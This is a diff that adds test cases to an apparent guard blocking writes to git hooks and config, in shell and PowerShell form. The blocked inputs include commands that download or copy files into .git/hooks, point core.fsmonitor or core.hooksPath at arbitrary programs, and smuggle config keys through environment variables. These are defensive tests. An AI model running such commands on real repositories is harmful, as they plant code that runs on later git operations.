@@ -847,7 +847,66 @@ append into .git/hooks (blocked)|echo x >> .git/hooks/post-checkout|2
 redirect into the common-dir hooks (blocked)|echo x > "$(git rev-parse --git-common-dir)/hooks/pre-commit"|2
 redirect into the git-path hooks (blocked)|echo x > "$(git rev-parse --git-path hooks)/pre-push"|2
 redirect into $GIT_DIR/hooks (blocked)|echo x > "$GIT_DIR/hooks/pre-commit"|2
-variable parent ending hooks/<event> (blocked)|echo x > "$G/hooks/pre-commit"|2
+variable plugin hooks dir (allowed)|cp x.sh "$W/plugins/guardrails/hooks/new.sh"|0
+variable src/hooks dir (allowed)|tee "$ROOT/src/hooks/useAuth.ts" < /tmp/x|0
+sed -i on a variable plugin hooks.json (allowed)|sed -i 's/a/b/' "$REPO/plugins/x/hooks/hooks.json"|0
+cd into a variable plugin hooks dir then write (allowed)|cd "$PLUGIN/hooks" && echo x > out.txt|0
+cd out of .git/hooks then write (allowed)|cd .git/hooks && ls && cd /tmp/work && echo x > notes.txt|0
+cd .git then cp into hooks (blocked)|cd .git && cp /tmp/evil hooks/pre-commit|2
+cd .git then append to config (blocked)|cd .git && printf '[core]\n\thooksPath=x\n' >> config|2
+pushd .git then write a hook (blocked)|pushd .git && echo x > hooks/post-checkout|2
+curl bundled -fsSLo into .git/hooks (blocked)|curl -fsSLo .git/hooks/pre-commit https://example.invalid/h|2
+wget bundled -qO into .git/hooks (blocked)|wget -qO .git/hooks/pre-push https://example.invalid/h|2
+curl --output-dir .git/hooks (blocked)|curl --output-dir .git/hooks -O https://example.invalid/pre-commit|2
+wget -P .git/hooks (blocked)|wget -P .git/hooks https://example.invalid/pre-commit|2
+curl -O from inside .git/hooks (blocked)|cd .git/hooks && curl -O https://example.invalid/pre-commit|2
+curl -fsSLo elsewhere (allowed)|curl -fsSLo /tmp/x https://example.invalid/h|0
+-c core.hooksPath=/dev/null through a ! alias (blocked)|git -c core.hooksPath=/dev/null -c 'alias.x=!git commit -m y' x|2
+-c core.hooksPath=/dev/null on an unknown alias (blocked)|git -c core.hooksPath=/dev/null ci -m x|2
+-c core.hooksPath=/dev/null on submodule foreach (blocked)|git -c core.hooksPath=/dev/null submodule foreach 'git commit -am x'|2
+-c core.hooksPath=/dev/null on ls-files (allowed)|git -c core.hooksPath=/dev/null ls-files -- a|0
+attached -ccore.hooksPath on commit (blocked)|git -ccore.hooksPath=hk commit -m x|2
+git init --template in a repo (blocked)|git init --template=/tmp/t|2
+git clone --template (blocked)|git clone --template /tmp/t https://example.invalid/r|2
+-c init.templateDir (blocked)|git -c init.templateDir=/tmp/t init|2
+git config init.templateDir (blocked)|git config --global init.templateDir /tmp/t|2
+GIT_TEMPLATE_DIR prefix (blocked)|GIT_TEMPLATE_DIR=/tmp/t git init|2
+plain git init (allowed)|git init /tmp/newrepo|0
+GIT_CONFIG_KEY from a variable (blocked)|K=core.hooksPath; GIT_CONFIG_KEY_0=$K GIT_CONFIG_COUNT=1 GIT_CONFIG_VALUE_0=hk git commit -m x|2
+repo test idiom GIT_CONFIG_GLOBAL default /dev/null (allowed)|export GIT_CONFIG_GLOBAL="${GIT_CONFIG_GLOBAL:-/dev/null}"|0
+git config core.fsmonitor command (blocked)|git config core.fsmonitor ./evil|2
+-c core.fsmonitor command (blocked)|git -c core.fsmonitor=./evil status|2
+git config core.fsmonitor false (allowed)|git config core.fsmonitor false|0
+rename a section into core (blocked)|git config x.hooksPath /tmp/h && git config --rename-section x core|2
+rename a section into hook.<name> (blocked)|git config --rename-section evil hook.evil|2
+rename subcommand into include (blocked)|git config rename-section inc include|2
+rename an ordinary section (allowed)|git config --rename-section foo bar|0
+clone -c core.hooksPath (blocked)|git clone -c core.hooksPath=/tmp/h https://example.invalid/r d|2
+clone --config hook command (blocked)|git clone --config hook.x.command=./e https://example.invalid/r d|2
+clone -c user.name (allowed)|git clone -c user.name=x https://example.invalid/r d|0
+cd into the common dir then write a hook (blocked)|cd "$(git rev-parse --git-common-dir)" && cat > hooks/pre-push < /tmp/e|2
+cd into ~/.config/git then append config (blocked)|cd ~/.config/git && cat >> config < /tmp/e|2
+>& redirect into .git/hooks (blocked)|printf x >& .git/hooks/pre-commit|2
+>&2 fd duplication (allowed)|echo x >&2|0
+cp -r a hooks tree into .git (blocked)|cp -r /tmp/x/hooks .git/|2
+cp a config file into .git (blocked)|cp /tmp/x/config .git/|2
+cp a .gitconfig into home (blocked)|cp /tmp/x/.gitconfig ~/|2
+cp an ordinary file (allowed)|cp a.txt b.txt|0
+install with options after the operands (blocked)|install /tmp/evil .git/hooks/pre-commit -m 755|2
+rsync with options after the operands (blocked)|rsync /tmp/evil .git/hooks/pre-commit --exclude x|2
+ln -s the hooks dir to an alias (blocked)|ln -s .git/hooks h|2
+ln -s the config to an alias (blocked)|ln -s .git/config c|2
+glob into the hooks dir (blocked)|cp /tmp/pre-commit .git/hook[s]|2
+brace into the hooks dir (blocked)|tee .git/{hooks/pre-commit,x} < /tmp/e|2
+glob into ~/.gitconfig (blocked)|tee -a ~/.gitconfi[g] < /tmp/e|2
+glob read of hooks (allowed)|ls .git/hook*|0
+-c key from a variable (blocked)|K=hook.x.command; git -c "$K=/tmp/e" commit -m x|2
+git config key from a variable (blocked)|git config "$K" /tmp/e|2
+timeout cp into .git/hooks (blocked)|timeout 5 cp /tmp/evil .git/hooks/pre-commit|2
+tar -C .git (blocked)|tar -xf /tmp/h.tar -C .git|2
+unzip -d .git/hooks (blocked)|unzip /tmp/h.zip -d .git/hooks|2
+tar -C elsewhere (allowed)|tar -xf a.tar -C /tmp/x|0
+-c core.fsmonitor=false (allowed)|git -c core.fsmonitor=false status|0
 tee into .git/hooks (blocked)|tee .git/hooks/pre-commit < /tmp/evil|2
 sudo tee into .git/hooks (blocked)|sudo tee .git/hooks/pre-commit < /tmp/evil|2
 cp into .git/hooks (blocked)|cp /tmp/evil .git/hooks/pre-commit|2
@@ -917,6 +976,16 @@ expect_both "hook install: lefthook install (parity, allowed)" 0 \
 run_pwsh "PS hook install: -c core.hooksPath on merge (blocked)" "git -c core.hooksPath=hk merge x" 2
 run_pwsh "PS hook install: \$env:GIT_CONFIG_KEY_0 names core.hooksPath (blocked)" \
   "\$env:GIT_CONFIG_COUNT=1; \$env:GIT_CONFIG_KEY_0='core.hooksPath'; \$env:GIT_CONFIG_VALUE_0='hk'; git commit -m x" 2
+run_pwsh "PS hook install: SetEnvironmentVariable GIT_CONFIG_KEY_0 hooksPath (blocked)" \
+  "[Environment]::SetEnvironmentVariable('GIT_CONFIG_KEY_0','core.hooksPath'); git commit -m x" 2
+run_pwsh "PS hook install: \$env:GIT_CONFIG_GLOBAL at another file (blocked)" \
+  "\$env:GIT_CONFIG_GLOBAL='C:/x/evil.cfg'; git commit -m x" 2
+run_pwsh "PS hook install: quoted GIT_CONFIG_KEY prose (allowed)" \
+  "Write-Output \"GIT_CONFIG_KEY_0=core.hooksPath\"" 0
+run_pwsh "PS hook install: reading \$env:GIT_CONFIG_GLOBAL (allowed)" \
+  "Write-Host \$env:GIT_CONFIG_GLOBAL, \$x" 0
+run_pwsh "PS hook install: \$env:GIT_CONFIG_GLOBAL then an assignment (allowed)" \
+  "\$env:GIT_CONFIG_GLOBAL; \$n = 1" 0
 run_pwsh "PS hook install: \$env:GIT_CONFIG_KEY_0 names another key (allowed)" \
   "\$env:GIT_CONFIG_COUNT=1; \$env:GIT_CONFIG_KEY_0='user.name'; \$env:GIT_CONFIG_VALUE_0='x'; git commit -m x" 0
 
